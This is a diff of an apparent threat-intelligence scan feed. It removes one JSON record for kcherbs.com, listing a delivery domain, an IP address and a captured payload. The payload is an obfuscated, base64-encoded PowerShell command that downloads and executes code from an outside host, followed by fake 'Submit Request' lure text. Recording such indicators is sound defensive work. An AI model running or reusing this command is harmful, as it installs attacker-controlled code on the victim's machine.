@@ -1353,20 +1353,5 @@
     "ResolvedDownloadUrl": [],
     "ReportId": "cmxqmqpjl02n80omlg4rj04h0",
     "ScannedAt": "2026-12-16T21:15:45.239000+00:00"
-  },
-  {
-    "UrlDomain": "kcherbs.com",
-    "DeliveryUrl": [
-      "sky.dolcefantasia.us"
-    ],
-    "PayloadUrl": [],
-    "IP": [
-      "104.199.117.94"
-    ],
-    "Related": [],
-    "Payload": "powershell powershell -E \"LgAoACcASQAnACsAKAAnAGEAJwB8ACUAIAAqAGMAZQAgADkANwAgADYAOQApACsAKAAnAGEAJwB8ACUAIAAqAGMAZQAgADkANwAgADgAOAApACkAKABpAHIAbQAgAHAAbwBzAHQAZQBsAGUAYwB0AGkAbwBuAC4AYwBvAG0AKQAKAAoA\";                                 Submit Request #385i42",
-    "ResolvedDownloadUrl": [],
-    "ReportId": "cmxqgwyd602js0omltmtdm4sg",
-    "ScannedAt": "2026-12-16T18:32:38.911000+00:00"
   }
 ]
